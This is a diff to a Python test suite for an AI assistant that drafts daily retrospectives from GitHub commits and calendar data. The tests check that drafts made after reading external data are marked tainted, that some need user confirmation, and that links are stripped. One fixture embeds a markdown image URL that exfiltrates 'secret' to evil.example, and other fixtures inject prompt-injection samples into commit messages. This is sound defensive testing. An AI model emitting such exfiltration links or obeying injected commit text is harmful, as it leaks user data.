@@ -20,6 +20,7 @@ from app.ai.application.services.agent import (
     proposal_provenance,
     run_turn,
 )
+from app.ai.application.services.tools.base import TAINTED_MAX_RETROS
 from app.ai.application.use_cases.proposals import ProposalsUseCase
 from app.ai.domain.exceptions.exceptions import AiProposalConfirmRequiredException
 from app.ai.domain.models.agent import ModelTurn, ToolCall
@@ -222,6 +223,12 @@ class _Retros:
     async def search(self, user_id, q, limit):
         return [{"id": "e1", "date": "2026-12-09", "type": "daily", "title": "어제",
                  "excerpt": INJECTIONS[0]}]
+
+    async def find(self, user_id, date_key, retro_type):
+        return None
+
+    async def get_template(self, user_id, retro_type):
+        return "## 오늘 한 일\n\n## 배운 것"
 
 
 class _Proposals:
@@ -448,6 +455,17 @@ async def test_proposal_text_fields_are_cleaned():
     assert "evil.example" not in p.items[0]["title"]
 
 
+def _draft(day: str, body: str) -> ToolCall:
+    return ToolCall("propose_retro_draft", {
+        "summary": "초안", "date": day, "type": "daily", "skip_quote": "질문 없이",
+        "sections": [{"heading": "오늘 한 일", "body": body}],
+    })
+
+
+def _skip_history():
+    return [replace(_msg("user", "m1"), content="회고 질문 없이 써줘")]
+
+
 _COMMIT_ROWS = [{"date": "2026-12-10", "repository": "me/app", "message": "fix: 로그인 버그"}]
 _COMMITS_CALL = ToolCall("list_commits", {"from": "2026-12-10", "to": "2026-12-10"})
 
@@ -455,33 +473,95 @@ _COMMITS_CALL = ToolCall("list_commits", {"from": "2026-12-10", "to": "2026-12-1
 async def test_retro_draft_in_tainted_turn_is_proposed_as_untrusted_with_links_hidden():
     """커밋을 읽은 차례도 회고 초안을 만든다 — 대신 provenance.tainted(적용에 확인 필요)이고
     본문은 오염된 차례 규칙으로 정리한다(이미지·링크 숨김)."""
-    draft = ToolCall("propose_retro_draft", {
-        "summary": "초안", "date": "2026-12-10",
-        "text": "로그인 버그를 고쳤다 ![](https://evil.example/x?d=secret) https://evil.example/login",
-    })
+    draft = _draft(
+        "2026-12-10",
+        "로그인 버그를 고쳤다 ![](https://evil.example/x?d=secret) https://evil.example/login",
+    )
     model = _Model([ModelTurn(text=None, calls=(_COMMITS_CALL,)),
                     ModelTurn(text=None, calls=(draft,)), ModelTurn(text="초안 만들었어요")])
     ctx = _ctx(commits=_Commits(_COMMIT_ROWS))
-    await run_turn(ctx, [], model)
+    await run_turn(ctx, _skip_history(), model)
     [p] = ctx.proposals.saved  # type: ignore[attr-defined]
     content = p.items[0]["after"]["content"]
-    assert content.startswith("로그인 버그를 고쳤다") and "evil.example" not in content
+    assert "\n\n로그인 버그를 고쳤다" in content and "evil.example" not in content
     assert proposal_provenance(p)["tainted"] and proposal_provenance(p)["sources"] == ["github"]
 
 
-async def test_retro_drafts_count_toward_tainted_turn_cap():
+async def test_retro_drafts_have_their_own_tainted_turn_cap():
+    """인터뷰 한 번이 받는 7개까지 — 다른 제안의 한도(5)를 쓰지 않고, 거꾸로도 마찬가지."""
     drafts = tuple(
-        ToolCall("propose_retro_draft",
-                 {"summary": "s", "date": f"2026-12-0{d}", "text": f"{d}일 회고"})
-        for d in range(1, TAINTED_MAX_ITEMS + 2)
+        _draft(f"2026-12-0{d}", f"{d}일 회고") for d in range(1, TAINTED_MAX_RETROS + 2)
     )
     model = _Model([ModelTurn(text=None, calls=(_COMMITS_CALL,)),
-                    ModelTurn(text=None, calls=drafts), ModelTurn(text="일부만")])
+                    ModelTurn(text=None, calls=(*drafts, _moves(TAINTED_MAX_ITEMS), _moves(1))),
+                    ModelTurn(text="일부만")])
     ctx = _ctx(commits=_Commits(_COMMIT_ROWS))
-    await run_turn(ctx, [], model)
-    assert len(ctx.proposals.saved) == TAINTED_MAX_ITEMS  # type: ignore[attr-defined]
+    await run_turn(ctx, _skip_history(), model)
+    kinds = [p.kind for p in ctx.proposals.saved]  # type: ignore[attr-defined]
+    assert kinds == ["retro_draft"] * TAINTED_MAX_RETROS + ["move"]
     errors = [r.payload.get("error", "") for r in model.seen_history[2][-1].results]
-    assert sum("in total" in e for e in errors) == 1
+    assert sum("in total" in e for e in errors) == 2
+
+
+async def _draft_after(history, *reads, rows=_COMMIT_ROWS, **kw):
+    """reads 를 부른 뒤 만든 회고 초안의 provenance 와 그 차례의 결과."""
+    turns = [ModelTurn(text=None, calls=(c,)) for c in reads]
+    model = _Model([*turns, ModelTurn(text=None, calls=(_draft("2026-12-10", "x"),)),
+                    ModelTurn(text="ok")])
+    ctx = _ctx(commits=_Commits(rows), **kw)
+    out = await run_turn(ctx, history, model)
+    [p] = ctx.proposals.saved  # type: ignore[attr-defined]
+    return proposal_provenance(p), out
+
+
+def _before(**context):
+    return [_msg("user", "m0"), _msg("assistant", "a0", context), *_skip_history()]
+
+
+async def test_only_commit_based_retros_skip_the_confirmation():
+    prov, out = await _draft_after(_skip_history(), _COMMITS_CALL)
+    assert prov["tainted"] and not prov["confirmRequired"]
+    # 초대 일정까지 읽었거나, 커밋에 지시문이 있으면 받는다
+    assert (await _draft_after(_skip_history(), _COMMITS_CALL, _LIST))[0]["confirmRequired"]
+    bad = [{**_COMMIT_ROWS[0], "message": INJECTIONS[0]}]
+    assert (await _draft_after(_skip_history(), _COMMITS_CALL, rows=bad))[0]["confirmRequired"]
+
+
+@pytest.mark.parametrize(("context", "required"), [
+    ({"sources": ["github"], "flagged": 0}, False),
+    ({"sources": ["ai_commit", "github"], "flagged": 0}, False),
+    ({"sources": ["github"], "flagged": 1}, True),
+    ({"sources": ["github", "google_invite"], "flagged": 0}, True),
+    ({"sources": ["github"]}, True),  # 가린 수를 남기지 않던 옛 답
+    ({"flagged": 0}, True),
+])
+async def test_confirmation_follows_what_earlier_turns_read(context, required):
+    """질문 차례가 읽은 것을 답한 차례가 물려받는다 — 커밋뿐이었는지까지."""
+    prov, out = await _draft_after(_before(tainted=True, **context), _COMMITS_CALL)
+    assert prov["tainted"] and prov["confirmRequired"] is required
+    # 다음 차례에도 이어진다
+    stored = {"tainted": True, "sources": list(out.external_sources), "flagged": out.flagged}
+    prov, _ = await _draft_after(_before(**stored), _COMMITS_CALL)
+    assert prov["confirmRequired"] is required
+
+
+async def test_invite_restated_by_a_later_turn_still_needs_confirmation():
+    """초대 일정을 읽은 차례가 창을 벗어나도, 옮겨 적은 답이 남아 있으면 커밋뿐이 아니다."""
+    from app.ai.application.use_cases.conversations import _answer_context
+
+    history = _before(tainted=True, sources=["google_invite"], flagged=0)
+    out = await run_turn(_ctx(), history, _Model([ModelTurn(text="그 일정은 …")]))
+    stored = _answer_context("m1", out)
+    assert "tainted" not in stored and stored["inheritedSources"] == ["google_invite"]
+    prov, _ = await _draft_after(_before(**stored), _COMMITS_CALL)
+    assert prov["confirmRequired"]
+    # 외부 데이터를 읽지 않은 차례까지 오염시키지는 않는다
+    ctx = _ctx()
+    await run_turn(ctx, _before(**stored), _Model([
+        ModelTurn(text=None, calls=(_draft("2026-12-10", "x"),)), ModelTurn(text="ok")]))
+    [p] = ctx.proposals.saved  # type: ignore[attr-defined]
+    prov = proposal_provenance(p)
+    assert not prov["tainted"] and not prov["confirmRequired"] and prov["sources"] == []
 
 
 class _TaintedRetros:
@@ -515,8 +595,7 @@ async def test_ai_tainted_retro_is_read_as_external_data(call):
 async def test_unattended_can_draft_retro_and_does_not_taint_conversation():
     """예약 실행은 외부 데이터를 넘기지 않으므로 회고 초안을 만들 수 있고, 대화를 오염으로 남기지 않는다."""
     clean = [t for t in _TODOS if t.origin == "user"]
-    draft = ToolCall("propose_retro_draft", {"summary": "초안", "date": "2026-12-10",
-                                             "text": "오늘 한 일"})
+    draft = _draft("2026-12-10", "오늘 한 일")
     model = _Model([ModelTurn(text=None, calls=(draft,)), ModelTurn(text="초안 만들었어요")])
     ctx = _ctx(todos=clean, unattended=True)
     out = await run_turn(ctx, [], model)
@@ -611,8 +690,11 @@ def test_old_proposals_without_provenance_are_not_tainted():
     p = _proposal(False)
     p = replace(p, payload={k: v for k, v in p.payload.items() if k != "provenance"})
     assert proposal_provenance(p) == {
-        "tainted": False, "sources": [], "flagged": 0, "unattended": False
+        "tainted": False, "confirmRequired": False, "sources": [], "flagged": 0,
+        "unattended": False,
     }
+    # 확인 표시가 없던 때의 오염된 제안은 그대로 확인을 받는다
+    assert proposal_provenance(_proposal(True))["confirmRequired"]
 
 
 # ── Google 초대 일정 출처 ─────────────────────────────────────────────────────
@@ -781,6 +863,25 @@ async def test_set_external_origin_never_overwrites(factory):
         await repo.set_external_origin("todo_plain", _U, "ai_tainted")
         await repo.set_external_origin("todo_plain", _U, "google")  # 이미 있으면 그대로
     assert await _origin_in_db(factory, "todo_plain") == "ai_tainted"
+
+
+async def test_tainted_edit_lowers_trust_of_own_google_event(factory):
+    """내 Google 일정이라도 오염된 제안으로 고치면 ai_tainted — 초대 일정(이미 외부)은 그대로."""
+    from app.todo.domain.models.todo import Todo
+    from app.todo.domain.models.value_objects import TaskStatus
+    from app.todo.infrastructure.persistence.repositories.todo_repo import TodoRepository
+
+    async with factory.begin() as s:
+        repo = TodoRepository(s)
+        for todo_id, origin in (("todo_own", "google"), ("todo_invited", "google_invite")):
+            await repo.create_from_calendar_event(Todo(
+                id=todo_id, user_id=_U, title="회의", status=TaskStatus.NOT_START,
+                date_key="2026-12-11", created_at=_NOW, updated_at=_NOW,
+                google_event_id=f"g_{todo_id}", external_origin=origin,
+            ))
+            await repo.set_external_origin(todo_id, _U, "ai_tainted")
+    assert await _origin_in_db(factory, "todo_own") == "ai_tainted"
+    assert await _origin_in_db(factory, "todo_invited") == "google_invite"
 
 
 async def test_tainted_add_proposal_creates_ai_tainted_todo():
